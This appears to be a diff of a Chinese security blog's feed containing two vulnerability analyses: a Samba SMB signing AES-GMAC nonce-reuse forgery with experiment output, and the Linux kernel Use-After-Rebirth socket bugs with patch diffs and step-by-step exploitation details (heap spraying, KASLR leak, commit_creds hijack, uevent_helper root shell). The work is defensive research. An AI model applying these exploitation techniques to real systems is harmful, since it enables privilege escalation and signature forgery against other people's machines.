+<h3 id="关闭-multichannel-后的错误响应路径"><a class="anchor" href="#关闭-multichannel-后的错误响应路径">#</a> 关闭 multichannel 后的错误响应路径</h3>
+<p>将配置改为  <code>server multi channel support = no</code>  后，bind 路径不再可用（带 BINDING 标志的请求直接返回 0xc00000d0）。但路径 B 依然有效：固定 MessageId=7，发送三种不同形状的请求即可得到三条带签名的错误响应：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">negotiated sign_algo=AES-128-GMAC  victim sid=0x100b319e</span><br><span class="line">plain   status=0xc0000203 len=73 signed_ok=True tag=695efaea66d3aa0f8c8a602fba1ff757</span><br><span class="line">bind    status=0xc00000d0 len=73 signed_ok=True tag=0179adad2eea142c5cf290c785dd78da</span><br><span class="line">noblob  status=0xc000000d len=73 signed_ok=True tag=e82001e14f3f233a239d12d631511d9f</span><br><span class="line">[gf2_128] polynomial degree 6 -&gt; 3 roots</span><br><span class="line">roots=3  filtered=3</span><br><span class="line">H_true in candidates: True</span><br><span class="line">candidate 0 -&gt; forged response verifies: False</span><br><span class="line">candidate 1 -&gt; forged response verifies: False</span><br><span class="line">candidate 2 -&gt; forged response verifies: True</span><br><span class="line">accepted candidate matches true H: True</span><br></pre></td></tr></table></figure>
+<p>这三条 73 字节响应只差 4 字节 status，差分多项式结构相同，无法通过第三条响应继续筛选。3 个候选根里只有一个是真的 H，攻击者需要逐个构造伪造响应去验证（实验里用真实密钥验签模拟客户端判定），命中一个即可。</p>
+<h3 id="与-aes-128-cmac-的对照实验"><a class="anchor" href="#与-aes-128-cmac-的对照实验">#</a> 与 AES-128-CMAC 的对照实验</h3>
+<p>保持相同请求流程，将服务端配置切换为  <code>server smb3 signing algorithms = AES-128-CMAC</code>  后重测：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">negotiated sign_algo=AES-128-CMAC (1 = AES-128-CMAC)</span><br><span class="line">ss2 status=0x0  cmac_verify=True</span><br><span class="line">oracle mid=7 status=0xc0000203 flags=0x9 signed=True cmac_verify=True tag=34cbfbe178a4ec268d852ba01d2286a4</span><br><span class="line">second oracle mid=7 tag=34cbfbe178a4ec268d852ba01d2286a4 identical=True</span><br></pre></td></tr></table></figure>
+<p>相同的签名 oracle 仍然存在（服务器依然用受害会话密钥给错误响应签名），但 CMAC 是确定性 PRF，没有 nonce 参数，同一消息签名两次得到的 tag 完全一致（ <code>identical=True</code> ），无法建立可求解的差分方程。这也解释了该问题只影响 GMAC。</p>
+<h2 id="samba-42314-的修复改动"><a class="anchor" href="#samba-42314-的修复改动">#</a> Samba 4.23.14 的修复改动</h2>
+<p>Samba 在 12 月 23 日的安全公告（CVE-2026-126983）里明确说明，bind 导致的 nonce 重用源自协议规格本身，无法在不修改协议的情况下修复，因此直接从客户端和服务端移除了 AES-128-GMAC。4.23.13 到 4.23.14 之间共有 14 条补丁与该 CVE 相关，主要改动如下：</p>
 <ul>
-<li>Hyunwoo Kim, oss-security: Use-After-Rebirth（<span class="exturl" data-url="aHR0cHM6Ly93d3cub3BlbndhbGwuY29tL2xpc3RzL29zcy1zZWN1cml0eS8yMDI2LzEyLzA5LzEyJUVGJUJDJTg5">https://www.openwall.com/lists/oss-security/2026/12/09/12）</span></li>
-<li>V4bel/UAR，含 143204 / 143466 完整分析（<span class="exturl" data-url="aHR0cHM6Ly9naXRodWIuY29tL1Y0YmVsL1VBUiVFRiVCQyU4OQ==">https://github.com/V4bel/UAR）</span></li>
-<li>patch  <code>8cc3aef0cb19</code> ：tcp: Do not allow buggy transitions between ehash and lhash2（<span class="exturl" data-url="aHR0cHM6Ly9naXQua2VybmVsLm9yZy9saW51cy84Y2MzYWVmMGNiMTk4MDQ5ODA1ZWNjMDYxYTJjYzdiNzliMGFlNDNlJUVGJUJDJTg5">https://git.kernel.org/linus/8cc3aef0cb198049805ecc061a2cc7b79b0ae43e）</span></li>
-<li>patch  <code>31c5ea8a3296</code> ：ipv6: Remove IPV6_ADDRFORM（<span class="exturl" data-url="aHR0cHM6Ly9naXQua2VybmVsLm9yZy9saW51cy8zMWM1ZWE4YTMyOTZlMTQ4NmFjMzRiY2NlYTQ1MmJmZThjMGJiMWY5JUVGJUJDJTg5">https://git.kernel.org/linus/31c5ea8a3296e1486ac34bccea452bfe8c0bb1f9）</span></li>
-<li>Debian Security Tracker: CVE-2026-143466（<span class="exturl" data-url="aHR0cHM6Ly9zZWN1cml0eS10cmFja2VyLmRlYmlhbi5vcmcvdHJhY2tlci9DVkUtMjAyNi0xNDM0NjYlRUYlQkMlODk=">https://security-tracker.debian.org/tracker/CVE-2026-143466）</span></li>
-<li>Ubuntu CVE page: CVE-2026-143466，CVSS 4.0 / 7.3 High（<span class="exturl" data-url="aHR0cHM6Ly91YnVudHUuY29tL3NlY3VyaXR5L0NWRS0yMDI2LTE0MzQ2NiVFRiVCQyU4OQ==">https://ubuntu.com/security/CVE-2026-143466）</span></li>
+<li><strong>patch 24</strong>：停止协商 GMAC。提交说明指出：“This can't be fixed without changing the protocol, so remove AES-128-GMAC from the list of known signing algorithms and from the defaults”。旧配置里如果仍保留 GMAC，将被忽略并输出告警。</li>
+<li><strong>patch 25</strong>：移除具体实现，删掉了  <code>smb2_signing.c</code>  中的 87 行签名代码、 <code>smb2_signing_key_create()</code>  里的 GMAC 分支以及  <code>smbstatus</code>  的相关输出。</li>
+<li><strong>patch 23</strong>：顺带修复了一个枚举解析 bug。 <code>smb311_capabilities_parse()</code>  判断未知枚举值时对比的是  <code>INT32_MAX</code> ，但  <code>parse_enum_val()</code>  实际返回  <code>INT32_MIN</code> 。如果不修复，删掉 GMAC 后旧配置中的  <code>AES-128-GMAC</code>  会被截断成  <code>0x0000</code> ，静默退化为 HMAC-SHA256；修复后未知算法名会被正确忽略。</li>
+<li><strong>patch 26</strong>：把三处以  <code>&gt;= SMB2_SIGNING_AES128_GMAC</code>  判断的规则改为  <code>&gt; SMB2_SIGNING_AES128_CMAC</code> （涵盖 bind 换算法仅限 legacy 算法、Cancel 的 mid=0 仅限 legacy 以及带 ASYNC_ID 的 Cancel 复用请求 mid）。</li>
+<li><strong>patch 27</strong>：将  <code>0x0002</code>  重命名为  <code>SMB2_SIGNING_AES128_GMAC_BROKEN</code> ，保留编号不再复用，未来若有修复后的协议版本需分配新 ID。</li>
+<li><strong>patch 30~32</strong>：让  <code>testparm</code>  和  <code>samba-tool testparm</code>  对配置中残留的 GMAC 输出告警。</li>
+<li><strong>patch 33</strong>：在  <code>WHATSNEW</code>  中记录移除原因和迁移提示。</li>
 </ul>
+<p>升级时需要注意一项兼容性变化：如果  <code>smb.conf</code>  里只写了  <code>server smb3 signing algorithms = AES-128-GMAC</code> ，升级后算法列表会变空，导致 SMB2/3 无法建立连接。建议直接删掉该行改用默认值，或在未升级版本上显式禁用（注意大写  <code>-AES-128-GMAC</code> ）：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="section">[global]</span></span><br><span class="line">server smb3 signing algorithms = -AES-128-GMAC</span><br><span class="line">client smb3 signing algorithms = -AES-128-GMAC</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798231814094-wirh2-gmac-fig2.png?v=2" alt="Samba 4.23.14 补丁与 ksmbd v3 六连补丁对照" /></p>
+<h2 id="ksmbd-的-v3-六组补丁"><a class="anchor" href="#ksmbd-的-v3-六组补丁">#</a> ksmbd 的 v3 六组补丁</h2>
+<p>同一时期，ksmbd 正在推进 AES-GMAC 支持（早期补丁的 2/2 已经实现了 GMAC）。Ian Bridges 评审时指出 multichannel bind 分支只检查了  <code>SMB2_FLAGS_SIGNED</code>  标志而未实际验签，该系列补丁随后调整为先修复签名校验顺序。v2 包含 4 条补丁，评审后补充了 2 条，形成 v3 六条补丁：</p>
+<ol>
+<li><strong>1/6</strong>：multichannel bind 请求按 MS-SMB2 3.3.5.2.4 使用  <code>Session.SigningKey</code>  验签。原代码  <code>__process_request()</code>  的通用验签对  <code>SESSION_SETUP</code>  豁免（此时  <code>work-&gt;sess</code>  尚未赋值），导致未验签请求直接进入认证并使用会话密钥签署响应。同时修复了一处取反逻辑遗漏，避免关闭 multichannel 时 SMB3 bind 请求误入 reauth 分支。</li>
+<li><strong>2/6</strong>：按协商出的算法签名，避免固定使用 CMAC（ <code>decode_sign_cap_ctxt</code>  保存的算法原先在  <code>init_smb3_11_server</code>  中被 CMAC 覆盖）。由于同一会话的不同连接可能协商不同算法，签名密钥需与各自的算法绑定。</li>
+<li><strong>3/6</strong>：重认证（reauth）同样执行验签；已绑定通道使用 channel key，不再统一使用 session key。此前伪造签名的 reauth 也能诱发服务器用会话密钥签署响应。</li>
+<li><strong>4/6</strong>：签署  <code>STATUS_NETWORK_SESSION_EXPIRED</code>  之前先校验 MessageId 和请求签名，修补原先先签后验导致的签名 oracle。</li>
+<li><strong>5/6</strong>：compound 请求按每条命令各自的 header 判断是否需要验签，不再只依据首条命令的 Flags。</li>
+<li><strong>6/6</strong>：遇到未知、无效或过期会话的请求时同样消耗 MessageId，补齐此前错误路径跳过的步骤。</li>
+</ol>
+<h2 id="连接级-messageid-与会话级密钥"><a class="anchor" href="#连接级-messageid-与会话级密钥">#</a> 连接级 MessageId 与会话级密钥</h2>
+<p>看到新连接的 MessageId 从 1 重新计数时，很容易误以为新连接也会派生新的密钥。实际上并非如此。SMB 3.1.1 的会话签名密钥是在建会话阶段由 SessionKey 经 KDF 一次性派生（label 为  <code>&quot;SMBSigningKey&quot;</code> ，输入包含 preauth integrity hash），此后同一会话下的所有连接共享这把密钥。</p>
+<p>规范要求 bind 阶段的 SESSION_SETUP 必须用  <code>Session.SigningKey</code>  验签，并不会因为新建连接而更换密钥。每条连接各自维护的 MessageId 计数器只负责去重和请求匹配，与密钥生命周期不在同一层。ksmbd 补丁 2/6 也体现了这一区分：session signing key 归属创建会话的连接，channel key 才属于各条独立通道，而绑定交换阶段仍在使用前者。</p>
+<h2 id="windows-三项缓解措施的局限"><a class="anchor" href="#windows-三项缓解措施的局限">#</a> Windows 三项缓解措施的局限</h2>
+<p>AES-128-CMAC 对照实验已经证明，同一种错误响应 oracle 在 CMAC 下依然存在，只是因为输出确定、没有 nonce，所以无法恢复密钥。这个漏洞的密码学根源在于 nonce 重复。</p>
+<p>微软在 12 月 23 日发布 ADV260003（CVSS 7.4，Spoofing），在正式补丁推出前给出了三个临时缓解选项。对照前面的实测结果，每一项都存在覆盖盲区：</p>
+<p><strong>选项 3：关闭 SMB Multichannel。</strong> 公告描述为 “eliminates the session-binding nonce reuse path”，只覆盖了 bind 这一条路径。Samba 4.23.13 在  <code>multichannel=no</code>  时的实测表明，路径 B 的错误响应签名依然可用（同 nonce 三条不同消息得到 3 个候选根，逐个验证后可使伪造响应通过验签）。如果其他实现也存在用受害会话密钥给错误响应签名的行为，单靠关闭 multichannel 并不安全。Samba 公告也明确提到该问题甚至不需要 multichannel。</p>
+<p><strong>选项 2：从签名算法顺序中移除 AES-GMAC。</strong>  <code>SigningAlgorithmOrder</code>  属于本机策略（客户端与服务端需分别配置并重启生效），它既不消除签名 oracle 本身，也不约束网内其他 SMB 实现（Samba、ksmbd 或各类 NAS 固件）。Samba 侧还需留意升级后旧配置写死 GMAC 导致列表为空的问题（见 patch 30~32 的告警）。此外微软注明 SMB over RDMA 环境不能采用此选项，改用非 GMAC 算法可能触发  <code>0x27</code>  bugcheck。</p>
+<p><strong>选项 1：强制启用 SMB 加密。</strong> 加密后的 PDU 不再依赖签名验证，伪造签名无法驱动文件操作。但它并未消除 nonce 重用本身，bind 阶段的 SESSION_SETUP 仍以明文签名方式交换，理论上仍可恢复 H，只是缺少可伪造的业务面。而且该措施要求所有相关共享均强制开启  <code>RequireEncryption</code> ，未加密共享仍走签名路径。在 RDMA 环境下，这是目前唯一可用的临时方案。</p>
+<p><strong>日志与检测盲区</strong>：以上三项都只是缩小攻击面，本身不会产生攻击告警。伪造成功后服务器验签完全正常；bind 属于正常的 multichannel 流程；路径 B 的请求在 Samba 上只会记一条 DEBUG (0) 级别的  <code>Bad SMB2 (sign_algo_id=2) signature for message</code> ，与普通损坏报文难以区分。即使 H 已被恢复，日志里也很难直接识别伪造行为。</p>
 ]]></content>
       <categories>
-        <category>计算机科学</category>
+        <category>安全研究</category>
       </categories>
       <tags>
+        <tag>漏洞复现</tag>
         <tag>漏洞分析</tag>
-        <tag>Linux内核</tag>
-        <tag>CVE-2026-143204</tag>
-        <tag>CVE-2026-143466</tag>
-        <tag>Use-After-Rebirth</tag>
+        <tag>Samba</tag>
+        <tag>CVE-2026-126983</tag>
       </tags>
   </entry>
   <entry>
@@ -5074,6 +4942,138 @@
         <tag>Vim</tag>
         <tag>modeline</tag>
         <tag>sandbox</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>Use-After-Rebirth 漏洞原理与 Debian 13 的修复状态检测</title>
+    <url>/2026/12/23/use-after-rebirth-cve-2026-143204-143466-socket-uapi-probe/</url>
+    <content><![CDATA[<h2 id="被移除的两条-socket-状态转换"><a class="anchor" href="#被移除的两条-socket-状态转换">#</a> 被移除的两条 socket 状态转换</h2>
+<p>2026-12-09，Hyunwoo Kim（@v4bel）在 oss-security 公布了 <strong>Use-After-Rebirth</strong> 漏洞类别。当一个 TCP socket 在 listener 与 connected 角色之间切换，或者从 IPv6 切换到 IPv4 时，上一阶段遗留的队列、指针或标志位可能仍保留在结构体里。相关编号是 CVE-2026-143204 和 CVE-2026-143466，涉及 7 个已写出利用的本地提权问题。利用全程<strong>不需要 user namespace</strong>：在 Ubuntu 26.04（ <code>7.0.0-30-generic</code> ）上可由普通账号提权至 root shell，也能从默认配置的 Docker 容器逃逸到宿主机；CVE-2026-143204 在三星 Galaxy S26 Ultra（One UI 9.5 beta， <code>SM-S948N</code> ）上还可以从  <code>untrusted_app</code>  域获取 root（Android 利用代码待厂商合入后公开）。两个漏洞的 CNA 评分为 CVSS 3.1 7.8，Ubuntu 对 143466 评为 7.3 High。</p>
+<p>这组修复的取舍比较干脆。维护者没有继续在 TCP 快路径上追加状态校验，而是直接废除了两条沿用近三十年的 UAPI 行为。 <code>8cc3aef0cb19</code>  记录 socket 被 unhash 时的状态，禁止  <code>listen()+shutdown()+connect()</code>  与  <code>connect()+connect(AF_UNSPEC)+listen()</code>  这两类角色转换，一律返回  <code>-EINVAL</code> ； <code>31c5ea8a3296</code>  移除了  <code>IPV6_ADDRFORM</code> ，相关 setsockopt 和 getsockopt 均返回  <code>ENOPROTOOPT</code> 。两个提交于 2026-09-08 合入 mainline（7.4-rc1），稳定版回移版本为 6.1.194、6.6.164、6.12.121、6.18.67 和 7.3.8。</p>
+<a id="more"></a>
+<p>手头的 Debian 13（ <code>6.12.115+deb13.1-amd64</code> ）是自用主机，没有运行利用代码，只做了三项不破坏内存的操作：对照阅读补丁 diff 与历史引入提交，结合本机 BTF 和  <code>/sys/kernel/slab</code>  重算公开分析中针对 Ubuntu 26.04 的偏移参数，以及编写 4 项纯 syscall 探针确认修复状态。结果 4 项探针均显示未修复，而且 Debian 13 的 TCPv6 slab 步长为 2624 而非公开文章中的 2560，导致 143466 的命中槽位整体发生了变化。</p>
+<h2 id="主线补丁改动"><a class="anchor" href="#主线补丁改动">#</a> 主线补丁改动</h2>
+<p><code>8cc3aef0cb19</code>  的提交说明解释了直接禁用状态转换的理由：“All the fix attempts would add more code to the fast path, which is not worth it. Instead of playing whack-a-mole … let's disallow these transitions.” 实际代码改动只有十几行：</p>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="comment">--- a/include/net/inet_connection_sock.h</span></span><br><span class="line"><span class="comment">+++ b/include/net/inet_connection_sock.h</span></span><br><span class="line">@@ -94,6 +94,7 @@ struct inet_connection_sock &#123;</span><br><span class="line"> 	__u32			  icsk_pmtu_cookie;</span><br><span class="line"><span class="addition">+	unsigned char		  unhashed_state;</span></span><br><span class="line"> 	const struct tcp_congestion_ops *icsk_ca_ops;</span><br><span class="line"></span><br><span class="line"><span class="comment">--- a/net/ipv4/inet_hashtables.c</span></span><br><span class="line"><span class="comment">+++ b/net/ipv4/inet_hashtables.c</span></span><br><span class="line">@@ int inet_hash(struct sock *sk) &#123;</span><br><span class="line"> 	WARN_ON(!sk_unhashed(sk));</span><br><span class="line"><span class="addition">+	if (unlikely(inet_csk(sk)-&gt;unhashed_state &amp;&amp;</span></span><br><span class="line"><span class="addition">+		     inet_csk(sk)-&gt;unhashed_state != TCP_LISTEN))</span></span><br><span class="line"><span class="addition">+		return -EINVAL;</span></span><br><span class="line"> 	ilb2 = inet_lhash2_bucket_sk(hashinfo, sk);</span><br><span class="line"></span><br><span class="line">@@ void inet_unhash(struct sock *sk) &#123;</span><br><span class="line"> 	sock_rps_delete_flow(sk);</span><br><span class="line"><span class="addition">+	inet_csk(sk)-&gt;unhashed_state = sk-&gt;sk_state;</span></span><br><span class="line"></span><br><span class="line">@@ int __inet_hash_connect(struct inet_timewait_death_row *death_row, ...) &#123;</span><br><span class="line"><span class="addition">+	if (unlikely(inet_csk(sk)-&gt;unhashed_state == TCP_LISTEN))</span></span><br><span class="line"><span class="addition">+		return -EINVAL;</span></span><br></pre></td></tr></table></figure>
+<p>逻辑很清晰： <code>inet_unhash()</code>  在 socket 移出哈希表时把当前状态存入 1 字节的  <code>unhashed_state</code> 。之后若要重新入表，曾经处于 LISTEN 状态的 socket 不允许进入 ehash（由  <code>__inet_hash_connect</code>  拒绝），曾处于其他状态的 socket 不允许重新进入 lhash2（由  <code>inet_hash</code>  拒绝，除  <code>TCP_LISTEN</code>  外）。 <code>inet_csk_clone_lock()</code>  同时加上了  <code>newicsk-&gt;unhashed_state = 0</code> ，避免处于 SYN_RECV 的子 socket 继承父 socket 的旧状态。</p>
+<p>另一条提交  <code>31c5ea8a3296</code>  更加彻底：删除了  <code>do_ipv6_setsockopt()</code>  里  <code>case IPV6_ADDRFORM:</code>  的 86 行代码以及  <code>do_ipv6_getsockopt()</code>  的对应分支，并一并清理了  <code>net/core/sock.c</code> 、 <code>af_inet.c</code> 、 <code>af_inet6.c</code>  中标注  <code>/* IPV6_ADDRFORM can change sk-&gt;sk_prot under us. */</code>  的注释与周边  <code>READ_ONCE</code> 。提交说明提到，该选项 1997 年写入 RFC 2133，1999 年就已从 RFC 2553 移除，systemd 的 socket activation 也不依赖它， <code>getsockopt(IPV6_ADDRFORM)</code>  可改用  <code>SO_DOMAIN</code> 。移除之后  <code>sk-&gt;sk_prot</code>  不再在中途切换，原本的并发防护也就不再需要。</p>
+<h2 id="cve-2026-143204-的竞态与对象重用"><a class="anchor" href="#cve-2026-143204-的竞态与对象重用">#</a> CVE-2026-143204 的竞态与对象重用</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798061676715-ym14y-blog_uar_143204.png?v=2" alt="CVE-2026-143204：两线程交叠导致 child 浅拷贝 OOO 树并提前释放，随后 512B fclone 槽重用" /></p>
+<p>问题根源在于检查时机过早。 <code>tcp_v6_rcv()</code>  完成 listener 状态检查后调用  <code>tcp_filter()</code> ，而后面的  <code>tcp_check_req()</code>  不再重新校验  <code>sk_state</code> ：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* net/ipv6/tcp_ipv6.c */</span></span><br><span class="line"><span class="keyword">if</span> (unlikely(sk-&gt;sk_state != TCP_LISTEN)) &#123;</span><br><span class="line">	...</span><br><span class="line">&#125; <span class="keyword">else</span> &#123;</span><br><span class="line">	sock_hold(sk);</span><br><span class="line">&#125;</span><br><span class="line"><span class="keyword">if</span> (!tcp_filter(sk, skb, &amp;drop_reason)) &#123;      <span class="comment">/* classic BPF 在这里跑 */</span></span><br><span class="line">	th = (<span class="keyword">const</span> struct tcphdr *)skb-&gt;data;</span><br><span class="line">	hdr = ipv6_hdr(skb);</span><br><span class="line">	tcp_v6_fill_cb(skb, hdr, th);</span><br><span class="line">	nsk = tcp_check_req(sk, skb, req, <span class="literal">false</span>, &amp;req_stolen, &amp;drop_reason);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>公开 PoC 利用了这个检查与使用之间的时间窗：在 AF_INET6 listener 上开启  <code>TCP_DEFER_ACCEPT</code>  并挂载 classic BPF 过滤器以略微拉长处理时间；线程 A 发送 1 字节包  <code>P</code> ，通过 listener 检查后停留在 filter 内。趁此间隙，线程 B 对同一 fd 调用  <code>connect(AF_UNSPEC)</code>  清空状态，再通过  <code>connect()</code>  建立正常连接（V/Q）并灌入乱序包，使  <code>out_of_order_queue</code>  和  <code>ooo_last_skb</code>  挂载到这个不再是 listener 的 socket 上。</p>
+<p>当线程 A 的包从 filter 返回后，依次进入  <code>tcp_check_req()</code> 、 <code>tcp_v6_syn_recv_sock()</code> 、 <code>tcp_create_openreq_child()</code> 、 <code>inet_csk_clone_lock()</code> 、 <code>sk_clone()</code>  和  <code>sock_copy()</code> 。 <code>tcp_create_openreq_child()</code>  初始化了多数成员，却漏掉了  <code>out_of_order_queue</code>  与  <code>ooo_last_skb</code> ，导致 child 获得父 socket 乱序树的<strong>浅拷贝</strong>。随后在  <code>inet_csk_complete_hashdance()</code>  调用  <code>inet_csk_reqsk_queue_add()</code>  时触发回退：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">spin_lock(&amp;<span class="built_in">queue</span>-&gt;rskq_lock);</span><br><span class="line"><span class="keyword">if</span> (unlikely(sk-&gt;sk_state != TCP_LISTEN)) &#123;</span><br><span class="line">	inet_child_forget(sk, req, child);   <span class="comment">/* → sk-&gt;sk_prot-&gt;disconnect(child) */</span></span><br><span class="line">	child = <span class="literal">NULL</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>inet_child_forget()</code>  调用  <code>tcp_disconnect(child)</code> ，其中的  <code>skb_rbtree_purge(&amp;tp-&gt;out_of_order_queue)</code>  会把 child 树里的  <code>sk_buff</code>  全部执行  <code>kfree_skb()</code> ，而 parent 的树根和  <code>ooo_last_skb</code>  仍指向这些已释放节点。此后 parent 如果再收到乱序包， <code>tcp_data_queue_ofo()</code>  中的  <code>tcp_ooo_try_coalesce(tp-&gt;ooo_last_skb, …)</code>  和  <code>rb_link_node()</code>  就会触发 UAF 读写。PoC 采用了另一种触发方式：再次对 parent 调用  <code>connect(AF_UNSPEC)</code> ，经由  <code>tcp_disconnect()</code>  再次清理残留树节点。</p>
+<div class="note info">
+<p><code>TCP_INFO.tcpi_rcv_ooopack</code>  是<strong>累计计数</strong>而非当前队列长度。公开 PoC 用它判断竞态是否成功：当出现  <code>tcpi_rcv_ooopack != 0</code>  且同时  <code>rmem_alloc == 0</code> 、 <code>backlog == 0</code>  时，说明乱序包确实接收过但内存已被清空，也就是 child 的  <code>tcp_disconnect()</code>  释放了共享的  <code>sk_buff</code> 。这种状态对比比直接观察队列长度更可靠。</p>
+</div>
+<p>UAF 之后的信息泄漏和对象对齐过程如下：泄漏阶段构造 80 字节  <code>L</code>  和 64 字节  <code>B</code>  两个数据包，提前创建 384 根 pipe，每根扩展至 128 KiB 环形缓冲并写入 8193 字节填满第三个  <code>pipe_buffer</code> ，随后通过  <code>B</code>  的  <code>MSG_PEEK</code>  读取偏移 +96 处的  <code>pipe_buffer[2].ops</code> （ <code>anon_pipe_buf_ops</code> ），减去基准地址并校验 2 MiB 对齐即可算出 KASLR slide。提权阶段利用了  <code>sk_buff</code>  大小 232 字节、fclone 对里第二个 skb 位于偏移 +232 的布局：48 字节的  <code>msg_msg</code>  头加上正文 +184 处伪造的假  <code>sk_buff</code>  正好对齐 232，464 字节正文对应 512 字节 slab 对象，与  <code>skbuff_fclone_cache</code> （512 字节）重合。向 4 个 CPU 各喷射 308 条、总计 1232 条消息后， <code>skb_release_head_state()</code>  会把  <code>destructor</code>  当作函数调用，其值设为  <code>commit_creds</code> ，参数则是同一块内存解读出来的  <code>cred</code> ，从而将 uid/euid 置 0。</p>
+<p>因为伪造的  <code>cred</code>  与 fclone 字段重叠， <code>cred.request_key_auth</code>  成为野指针，当前进程<strong>不能再执行 fork/execve</strong>。PoC 在触发前预先 fork 出一个 Helper 进程保留正常凭据；主进程提权后把自身二进制复制到  <code>/usr/local/bin/.privhelper</code> ，执行  <code>fchown(0, gid)</code>  和  <code>fchmod(04750)</code> ，再通知 Helper 去 exec 该 setuid 程序并由它调用  <code>setresuid(0,0,0)</code>  启动 shell。</p>
+<h2 id="cve-2026-143466-的-pinet6-悬空问题"><a class="anchor" href="#cve-2026-143466-的-pinet6-悬空问题">#</a> CVE-2026-143466 的 pinet6 悬空问题</h2>
+<p>第二个漏洞利用了 IPv6 扩展结构体的残留。IPv4 客户端连入 IPv6 listener 时， <code>tcp_v6_syn_recv_sock()</code>  会把  <code>tcp_v6_mapped_child_init</code>  传给 IPv4 子 socket 创建流程，生成的 child 是  <code>tcp6_sock</code> ，其  <code>inet_sock.pinet6</code>  指向<strong>自身分配空间尾部的 IPv6 结构</strong>。随后对处于 established 状态的 child 调用  <code>setsockopt(IPPROTO_IPV6, IPV6_ADDRFORM, PF_INET)</code> ：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">case</span> IPV6_ADDRFORM:</span><br><span class="line">	<span class="keyword">if</span> (val == PF_INET) &#123;</span><br><span class="line">		<span class="keyword">if</span> (sk-&gt;sk_state != TCP_ESTABLISHED) &#123; retv = -ENOTCONN; <span class="keyword">break</span>; &#125;</span><br><span class="line">		...</span><br><span class="line">		WRITE_ONCE(sk-&gt;sk_prot, &amp;tcp_prot);</span><br><span class="line">		WRITE_ONCE(icsk-&gt;icsk_af_ops, &amp;ipv4_specific);</span><br><span class="line">		WRITE_ONCE(sk-&gt;sk_socket-&gt;ops, &amp;inet_stream_ops);</span><br><span class="line">		WRITE_ONCE(sk-&gt;sk_family, PF_INET);</span><br><span class="line">		...</span><br><span class="line">		inet6_cleanup_sock(sk);</span><br></pre></td></tr></table></figure>
+<p>这里把  <code>sk_prot</code> 、 <code>icsk_af_ops</code> 、 <code>socket-&gt;ops</code> 、 <code>sk_family</code>  都切换成了 IPv4 版本，却保留了  <code>pinet6</code>  和  <code>sk_destruct</code> 。再执行  <code>connect(AF_UNSPEC)</code>  清空状态并重新 bind/listen 作为 IPv4 listener 使用时，新连入的 child 由  <code>tcp_v4_syn_recv_sock()</code>  创建，可选回调参数传入  <code>NULL</code> （只有 IPv6 路径的  <code>ipv4_specific.syn_recv_sock</code>  会传入  <code>tcp_v6_mapped_child_init</code> ）。因此 child 从 <strong>TCP 缓存</strong>（2368 字节的  <code>tcp_sock</code> ）分配，但经由  <code>sock_copy()</code>  继承了 parent 的  <code>pinet6</code>  指针和  <code>tcp6_destruct_sock</code>  析构函数。</p>
+<p>当 parent 被释放后，那段  <code>ipv6_pinfo</code>  内存会归还给分配器。等 child 最终关闭时，调用路径进入  <code>sk_destruct()</code> 、 <code>tcp6_destruct_sock()</code> 、 <code>inet6_sock_destruct()</code>  直至  <code>inet6_cleanup_sock()</code> ：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">void</span> <span class="title">inet6_cleanup_sock</span><span class="params">(struct sock *sk)</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">	<span class="class"><span class="keyword">struct</span> <span class="title">ipv6_pinfo</span> *<span class="title">np</span> = <span class="title">inet6_sk</span>(<span class="title">sk</span>);</span>   <span class="comment">/* 拿到的是已释放 parent 的尾巴 */</span></span><br><span class="line">	<span class="class"><span class="keyword">struct</span> <span class="title">sk_buff</span> *<span class="title">skb</span>;</span></span><br><span class="line">	...</span><br><span class="line">	skb = xchg(&amp;np-&gt;pktoptions, <span class="literal">NULL</span>);      <span class="comment">/* 8 字节写 0 */</span></span><br><span class="line">	kfree_skb(skb);</span><br><span class="line">	...</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>如果这 8 字节清零操作恰好落在存活的  <code>cred</code>  结构体上，被覆盖的正是  <code>fsuid</code>  和  <code>fsgid</code> （偏移 32 和 36），它们直接决定文件系统权限检查。在 Ubuntu 26.04 的参数下， <code>tcp6_sock</code>  大小 2560 字节、IPv6 尾部偏移 2432、 <code>pktoptions</code>  在尾部内偏移 +96（绝对偏移 2528）； <code>cred</code>  缓存步长为 192、 <code>fsuid</code>  位于 +32，因此方程  <code>((2560·i + 2528) mod 4096) = 192·j + 32</code>  在  <code>i = 0, 1, 8, 9</code>  四个槽位成立。PoC 创建 384 对 listener/child，用 160 对 AF_UNIX socket 各写入 32768/32767 字节促发页回收与整理，把 6800 个 victim（另加三倍诱饵）的  <code>cred</code>  布局到回收页内；关闭 child 后根据  <code>setfsuid(-1)</code>  返回值识别命中的 victim，随后写入  <code>/sys/kernel/uevent_helper</code>  并触发  <code>/sys/class/mem/null/uevent</code> ，借脚本将副本  <code>chown 0:0</code>  及  <code>chmod 04711</code>  后启动 root shell。</p>
+<h2 id="在-debian-13-上检查修复状态"><a class="anchor" href="#在-debian-13-上检查修复状态">#</a> 在 Debian 13 上检查修复状态</h2>
+<p>检查全部使用只读信息或本机回环自建 socket，不涉及任何提权操作：</p>
